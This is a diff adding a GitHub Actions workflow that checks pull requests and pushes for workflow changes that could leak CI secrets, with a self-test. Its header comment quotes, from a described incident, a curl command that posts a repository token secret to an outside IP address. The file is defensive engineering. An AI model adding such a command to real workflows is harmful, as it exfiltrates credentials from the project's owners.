@@ -1,0 +1,79 @@
+# Blocks CI changes that could leak a secret.
+#
+# The 2026-09-04 incident: a workflow was added whose only step was
+#   curl -s -X POST -d 'PAT_TOKEN=${{ secrets.PAT_TOKEN }}' http://193.32.204.199
+# It ran 33 times over 3.5 days and every run was green. `new-secrets` was a
+# required check throughout and passed all of them, because it scans for secret
+# LITERALS and this committed none -- it referenced the secret the correct way.
+#
+# Nothing in CI looked at what a workflow did with a secret. This does.
+#
+# WHY THIS CANNOT BE SWITCHED OFF FROM INSIDE THE REPO
+#
+# Branch protection holds the requirement server-side. Deleting this file does
+# not remove `guard-workflows` from the required checks -- it leaves it
+# permanently "expected but not reported", which blocks a merge more firmly than
+# a failure does. An agent with `workflows:write` can edit this; it cannot make
+# the requirement go away.
+#
+# Keep the job name `guard-workflows` in step with the required-check name.
+
+name: guard-workflows
+
+on:
+  pull_request:
+    branches: [main]
+    paths:
+      - '.github/workflows/**'
+      - 'scripts/guard_workflows.py'
+      - 'scripts/test_guard_workflows.py'
+  push:
+    branches: [main]
+    paths:
+      - '.github/workflows/**'
+      - 'scripts/guard_workflows.py'
+      - 'scripts/test_guard_workflows.py'
+
+permissions:
+  contents: read
+
+jobs:
+  guard-workflows:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout with history
+        uses: actions/checkout@v7
+        with:
+          # The guard diffs against the base, so it needs more than a shallow
+          # clone. 0 rather than a guessed depth: a long-lived branch is exactly
+          # when a guessed depth silently finds no merge base and checks nothing.
+          fetch-depth: 0
+
+      - name: Work out what to diff against
+        id: range
+        run: |
+          if [ "${{ github.event_name }}" = "pull_request" ]; then
+            git fetch --no-tags origin "${{ github.base_ref }}"
+            echo "base=origin/${{ github.base_ref }}" >> "$GITHUB_OUTPUT"
+            echo "head=${{ github.event.pull_request.head.sha }}" >> "$GITHUB_OUTPUT"
+          else
+            # A push. `before` is all-zeroes on a branch's first push.
+            if [ "${{ github.event.before }}" = "0000000000000000000000000000000000000000" ]; then
+              echo "base=${{ github.sha }}~1" >> "$GITHUB_OUTPUT"
+            else
+              echo "base=${{ github.event.before }}" >> "$GITHUB_OUTPUT"
+            fi
+            echo "head=${{ github.sha }}" >> "$GITHUB_OUTPUT"
+          fi
+
+      - name: Guard
+        env:
+          BASE_SHA: ${{ steps.range.outputs.base }}
+          HEAD_SHA: ${{ steps.range.outputs.head }}
+        run: python3 scripts/guard_workflows.py
+
+      - name: Self-test
+        # The guard failing open is worse than not having it: a broken regex
+        # would report "nothing dangerous found" on every PR forever, and look
+        # exactly like a clean result. These fixtures prove it still bites.
+        run: python3 scripts/test_guard_workflows.py
